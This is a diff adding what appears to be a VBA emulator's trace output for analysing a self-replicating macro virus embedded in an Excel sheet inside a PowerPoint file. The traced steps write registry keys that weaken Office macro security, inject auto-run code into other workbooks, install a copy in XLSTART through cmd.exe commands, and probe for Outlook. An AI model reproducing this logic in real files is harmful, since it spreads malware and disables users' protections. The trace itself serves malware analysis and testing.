@@ -1,0 +1,114 @@
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:2::auto_open , FullEvaluation    , auto_open()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:3::auto_open , FullEvaluation    , Application.DisplayAlerts = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:5::auto_open , FullEvaluation    , Application.ScreenUpdating = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:37::delete_this_wk , FullEvaluation    , delete_this_wk()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:42::delete_this_wk , FullEvaluation    , Set VBProj = Object(ThisWorkbook.VBProject)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:43::delete_this_wk , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:43::delete_this_wk , PartialEvaluation , Set VBComp = Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:44::delete_this_wk , PartialEvaluation , Set CodeMod = Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:45::delete_this_wk , PartialEvaluation , With Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:46::delete_this_wk , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.DeleteLines(1, Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.CountOfLines)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:13::copytoworkbook , FullEvaluation    , copytoworkbook()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:15::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:15::copytoworkbook , PartialEvaluation , With Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:16::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(1, "Public WithEvents xx As Application")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:17::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(2, "Private Sub Workbook_open()")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:18::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(3, "Set xx = Application")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:19::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(4, "On Error Resume Next")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:20::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(5, "Application.DisplayAlerts = False")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:21::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(6, "Call do_what")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:22::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(7, "End Sub")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:23::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(8, "Private Sub xx_workbookOpen(ByVal wb As Workbook)")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:24::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(9, "On Error Resume Next")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:25::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(10, "wb.VBProject.References.AddFromGuid _")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:26::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(11, "GUID:=\"{0002E157-0000-0000-C000-000000000046}\", _")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:27::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(12, "Major:=5, Minor:=3")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:28::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(13, "Application.ScreenUpdating = False")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:29::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(14, "Application.DisplayAlerts = False")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:30::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(15, "copystart wb")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:31::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(16, "Application.ScreenUpdating = True")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:32::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(17, "End Sub")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:8::auto_open , PartialEvaluation , Sheets(...)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:8::auto_open , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:8::auto_open , PartialEvaluation , IF Sheets(1).Name <> "Macro1" -> Sheets(1).Name <> "Macro1"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:9::auto_open , PartialEvaluation , Object(ThisWorkbook).Save()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:10::auto_open , FullEvaluation    , Application.ScreenUpdating = true
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ThisWorkbook.cls:11::Workbook_open , FullEvaluation    , Workbook_open()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ThisWorkbook.cls:12::Workbook_open , FullEvaluation    , Set xx = Object(Application)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ThisWorkbook.cls:13::Workbook_open , FullEvaluation    , On Error ResumeNext
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ThisWorkbook.cls:14::Workbook_open , FullEvaluation    , Application.DisplayAlerts = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:50::do_what , FullEvaluation    , do_what()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:690::RestoreAfterOpen , FullEvaluation    , RestoreAfterOpen()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:692::RestoreAfterOpen , FullEvaluation    , On Error ResumeNext
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:693::RestoreAfterOpen , PartialEvaluation , del_sht = ActiveSheet.Name
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:694::RestoreAfterOpen , FullEvaluation    , Application.ScreenUpdating = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:695::RestoreAfterOpen , FullEvaluation    , Application.DisplayAlerts = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:696::RestoreAfterOpen , PartialEvaluation , FOR Each sht in Object(ThisWorkbook.Sheets)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:699::RestoreAfterOpen , PartialEvaluation , Sheets(...)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:699::RestoreAfterOpen , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:699::RestoreAfterOpen , PartialEvaluation , Sheets(...).Range("A1:F15")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:699::RestoreAfterOpen , PartialEvaluation , FOR Each rng in Sheets(...).Range("A1:F15")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:706::RestoreAfterOpen , FullEvaluation    , Application.ScreenUpdating = true
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:194::OpenDoor , FullEvaluation    , OpenDoor()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:198::OpenDoor , FullEvaluation    , On Error ResumeNext
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:199::OpenDoor , FullEvaluation    , VS = Object(Application.Version)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:200::OpenDoor , EnvEmulation      , CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:200::OpenDoor , FullEvaluation    , Set Fso = Object(scRiPTinG.fiLEsysTeMoBjEcT)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:202::OpenDoor , FullEvaluation    , RK1 = "HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:203::OpenDoor , FullEvaluation    , RK2 = "HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:204::OpenDoor , FullEvaluation    , RK3 = "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:205::OpenDoor , FullEvaluation    , RK4 = "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:207::OpenDoor , FullEvaluation    , KValue1 = 1
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:208::OpenDoor , FullEvaluation    , KValue2 = 1
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:217::WReg , FullEvaluation    , WReg()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:223::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM", 1, "REG_DWORD")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:217::WReg , FullEvaluation    , WReg()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:223::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level", 1, "REG_DWORD")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:217::WReg , FullEvaluation    , WReg()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:223::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM", 1, "REG_DWORD")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:217::WReg , FullEvaluation    , WReg()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:219::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:223::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level", 1, "REG_DWORD")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:174::Microsofthobby , FullEvaluation    , Microsofthobby()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:177::Microsofthobby , FullEvaluation    , On Error ResumeNext
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:178::Microsofthobby , FullEvaluation    , myfile0 = "C:\\Users\\Public\\Documents\\Book1.xlsm"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:179::Microsofthobby , FullEvaluation    , MyFile = "C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:257::WorkbookOpen , FullEvaluation    , WorkbookOpen()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:258::WorkbookOpen , FullEvaluation    , WorkbookOpen = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:259::WorkbookOpen , FullEvaluation    , On Error GoTo { target: "WorkBookNotOpen" }
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:260::WorkbookOpen , PartialEvaluation , Object(Application).Workbooks("k4.xls")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:260::WorkbookOpen , PartialEvaluation , IF Len(Application.Workbooks(WorkBookName).Name) > 0 -> Len(Application.Workbooks(WorkBookName).Name) > 0
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:264::WorkbookOpen , FullEvaluation    , WorkBookNotOpen:
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:181::Microsofthobby , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:181::Microsofthobby , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c attrib -S -h \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:182::Microsofthobby , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:182::Microsofthobby , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:183::Microsofthobby , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:183::Microsofthobby , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:186::Microsofthobby , FullEvaluation    , Application.ScreenUpdating = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:187::Microsofthobby , FullEvaluation    , ThisWorkbook.IsAddin = true
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:188::Microsofthobby , PartialEvaluation , Object(ThisWorkbook).SaveCopyAs("C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:189::Microsofthobby , FullEvaluation    , ThisWorkbook.IsAddin = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:190::Microsofthobby , FullEvaluation    , Application.ScreenUpdating = true
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:267::ActionJudge , FullEvaluation    , ActionJudge()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:274::ActionJudge , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:274::ActionJudge , FullEvaluation    , Set WshShell = Object(WScript.Shell)
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:275::ActionJudge , PartialEvaluation , Object(WScript.Shell).RegRead("HKEY_CLASSES_ROOT\\mailto\\shell\\open\\command\\")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:275::ActionJudge , PartialEvaluation , IF Not InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\mailto\shell\open\command\")), "OUTLOOK.EXE") > 0 -> Not InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\mailto\shell\open\command\")), "OUTLOOK.EXE") > 0
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:592::if_outlook_open , FullEvaluation    , if_outlook_open()
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:593::if_outlook_open , EnvEmulation      , GetObject("WinMgmts:")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:593::if_outlook_open , PartialEvaluation , Object(WinMgmts:).InstancesOf("Win32_Process")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:593::if_outlook_open , PartialEvaluation , Set objs = Object(WinMgmts:).InstancesOf("Win32_Process")
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:594::if_outlook_open , FullEvaluation    , if_outlook_open = false
+VBA:ppt/embeddings/Microsoft_Excel_97-2003_Worksheet5.xls/ToDOLE.bas:595::if_outlook_open , PartialEvaluation , FOR Each obj in Object(WinMgmts:).InstancesOf("Win32_Process")
